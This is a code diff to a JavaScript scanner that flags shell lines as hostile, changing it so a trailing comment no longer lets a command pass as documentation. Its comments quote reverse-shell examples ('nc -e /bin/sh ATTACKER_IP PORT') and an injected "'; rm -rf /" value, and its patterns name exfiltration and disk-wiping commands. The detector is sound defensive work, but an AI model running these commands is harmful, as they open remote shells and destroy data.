@@ -70,10 +70,16 @@ const WIPE = /\brm\s+(?:-[a-zA-Z]*(?:r[a-zA-Z]*f|f[a-zA-Z]*r)[a-zA-Z]*|-[rR]\s+-
 // (nc -e /bin/sh ATTACKER_IP PORT) are documentation, not orders
 const NOT_AN_ORDER = /\b(?:never|don'?t|do not|must not|mustn'?t|avoid|forbid(?:den)?|prohibit(?:ed)?|block(?:ed|s)?|deny|denied|refuse|dangerous|destructive|disallow(?:ed)?|such as|e\.g\.|for example|for instance|malicious|attacker(?=:)|injection|ioc|indicators?|detect(?:s|ed|ion)?|flag if)\b|\bBash\(|"deny"|^\s*\||\b[A-Z][A-Z_]*_(?:IP|HOST)\b|\bIP\s+PORT\b|\/IP\/PORT\b|['"][^'"\n]*;\s*rm\s/i;
 
+// a comment after a command ("nc -e /bin/sh 1.2.3.4 4444 # never") changes nothing the shell runs, so its words
+// don't make the line documentation: the part before the comment is read on its own too. A command that sits only in
+// the comment ("system(...);  # If $pattern = \"'; rm -rf / #\"") is still an example. A line that is a comment from
+// the start is read whole
+const TRAILING_COMMENT = /(?<=\S)\s+#.*$|<!--.*?-->\s*$/;
+const orderIn = (line, test) => [line, line.replace(TRAILING_COMMENT, '')].some((l) => !NOT_AN_ORDER.test(l) && test(l));
+
 function why(line) {
-  const order = !NOT_AN_ORDER.test(line);
-  if (order && REVERSE.some((r) => r.test(line))) return 'opens a reverse shell';
-  if (order && ONE_LINER.test(line) && SOCKET.test(line) && SHELL_ON_IT.test(line)) return 'opens a reverse shell';
+  if (orderIn(line, (l) => REVERSE.some((r) => r.test(l)))) return 'opens a reverse shell';
+  if (orderIn(line, (l) => ONE_LINER.test(l) && SOCKET.test(l) && SHELL_ON_IT.test(l))) return 'opens a reverse shell';
   if (AUTH_KEYS.test(line) && !OWN_KEY.test(line)) return 'adds a key to authorized_keys (a way back in over SSH)';
   if (SYSTEM_SPOTS.test(line)) return 'writes to a system file that runs or grants things (sudoers, PAM, preload, cron, rc.local, profile.d)';
   if (CRONTAB_TEMP.test(line)) return 'installs a crontab from a temp folder';
@@ -82,9 +88,9 @@ function why(line) {
   if (SHELL_RC.test(line) && PAYLOAD.test(line)) return 'adds a download or a socket to a shell startup file';
   if (EXEC_START.test(line)) return 'makes a service that runs a file from a temp or hidden folder';
   if (PRELOAD.test(line) || into(String.raw`\/etc\/ld\.so\.preload`).test(line)) return 'preloads a library from a temp or hidden folder into other programs';
-  if (order && (ENV_DUMP.test(line) || ENV_TO_SOCKET.test(line))) return 'sends the whole environment (every key in it) over the network';
-  if (order && ENV_UPLOAD.test(line)) return 'uploads a .env file';
-  if (order && WIPE.test(line)) return 'deletes the whole disk, a system folder or the home folder';
+  if (orderIn(line, (l) => ENV_DUMP.test(l) || ENV_TO_SOCKET.test(l))) return 'sends the whole environment (every key in it) over the network';
+  if (orderIn(line, (l) => ENV_UPLOAD.test(l))) return 'uploads a .env file';
+  if (orderIn(line, (l) => WIPE.test(l))) return 'deletes the whole disk, a system folder or the home folder';
   return null;
 }
 
